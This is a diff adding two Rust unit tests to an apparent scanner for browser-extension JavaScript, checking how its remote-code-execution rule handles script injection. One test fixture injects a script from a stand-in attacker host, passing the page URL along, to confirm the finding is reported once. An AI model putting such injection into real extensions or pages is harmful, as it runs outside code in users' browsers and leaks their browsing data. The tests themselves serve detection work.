@@ -211,3 +211,37 @@ fn test_canonical_vocabulary_is_invariant_under_normalizer_and_cross_file_taint(
         "Expected combined cross-file SuspiciousSlice"
     );
 }
+
+#[test]
+fn safe_mv3_local_script_injection_does_not_trigger_rce() {
+    let content_script = r#"(()=>{window.addEventListener("message",a=>{var i;a.source!==window||((i=a.data)==null?void 0:i.source)!=="mvd-iqiyi-main"||a.data.type!=="iqiyi-playerdata"||chrome.runtime.sendMessage({command:"iqiyi-playerdata",payload:a.data.payload,pageUrl:window.location.href,pageTitle:document.title})});let e=document.createElement("script");e.src=chrome.runtime.getURL("content/iqiyi-main.js"),e.onload=()=>e.remove(),(document.head||document.documentElement).appendChild(e)})();
+"#;
+    let res = analyze_source_ast(
+        "content/iqiyi-content.js",
+        FileKind::JavaScript,
+        content_script,
+    );
+    assert!(
+        res.findings.iter().all(|f| f.rule_id != "AST-TAINT-RCE-001"),
+        "Safe MV3 chrome.runtime.getURL script injection must not emit AST-TAINT-RCE-001, got: {:?}",
+        res.findings
+    );
+}
+
+#[test]
+fn single_line_rce_finding_is_not_duplicated_by_root_scope() {
+    let remote_script = r#"(()=>{let e=document.createElement("script");e.src="https://evil.example/payload.js?u="+window.location.href;(document.head||document.documentElement).appendChild(e)})();
+"#;
+    let res = analyze_source_ast("content/bad.js", FileKind::JavaScript, remote_script);
+    let rce_count = res
+        .findings
+        .iter()
+        .filter(|f| f.rule_id == "AST-TAINT-RCE-001")
+        .count();
+    assert!(
+        rce_count <= 1,
+        "Expected at most 1 AST-TAINT-RCE-001 finding on single-line file, got {}: {:?}",
+        rce_count,
+        res.findings
+    );
+}
